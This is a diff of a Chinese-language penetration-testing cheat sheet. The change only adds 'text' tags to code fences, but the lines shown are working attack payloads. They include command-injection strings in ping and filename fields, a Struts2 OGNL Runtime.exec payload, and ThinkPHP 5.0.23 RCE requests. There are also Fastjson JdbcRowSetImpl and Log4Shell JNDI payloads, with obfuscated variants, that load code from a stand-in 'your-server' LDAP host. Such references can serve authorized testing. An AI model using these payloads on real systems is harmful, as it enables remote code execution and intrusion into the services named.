@@ -33,7 +33,7 @@ $(id)
 
 ### 1.2 常见注入位置
 
-```
+```text
 ping 功能页:    target=127.0.0.1;id
 文件上传路径:   filename=|id|
 SMTP 邮件注入:  收件人/主题/正文 含命令拼接
@@ -216,7 +216,7 @@ export TERM=xterm                                  # 终端类型
 
 ### 6.1 Struts2
 
-```
+```text
 # S2-001 ~ S2-062, 常见检测:
 /struts2-showcase/actionChain1.action
 → OGNL %{(#_memberAccess['allowStaticMethodAccess']=true).(#cmd='id').(#ret=@java.lang.Runtime@getRuntime().exec(#cmd).getInputStream())...}
@@ -224,7 +224,7 @@ export TERM=xterm                                  # 终端类型
 
 ### 6.2 ThinkPHP
 
-```
+```text
 # ThinkPHP 5.0.23 RCE
 http://target.com/index.php?s=captcha
 _method=__construct&filter[]=system&method=get&server[REQUEST_METHOD]=id
@@ -235,7 +235,7 @@ http://target.com/index.php?s=index/\think\Request/input&filter=system&data=id
 
 ### 6.3 Fastjson
 
-```
+```text
 # Fastjson <=1.2.80
 {"@type":"java.net.Inet4Address","val":"your-dns.dnslog.com"}
 {"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://your-server/Exploit","autoCommit":true}
@@ -243,7 +243,7 @@ http://target.com/index.php?s=index/\think\Request/input&filter=system&data=id
 
 ### 6.4 Log4j (Log4Shell)
 
-```
+```text
 # JNDI 注入
 ${jndi:ldap://your-server/a}
 ${${lower:j}ndi:ldap://your-server/a}
@@ -252,7 +252,7 @@ ${${::-j}${::-n}${::-d}${::-i}:ldap://your-server/a}
 
 ### 6.5 Shiro (RememberMe)
 
-```
+```text
 # Cookie: rememberMe=xxx
 # → 识别特征: Set-Cookie 含 rememberMe=deleteMe
 # → shiro_attack 工具利用
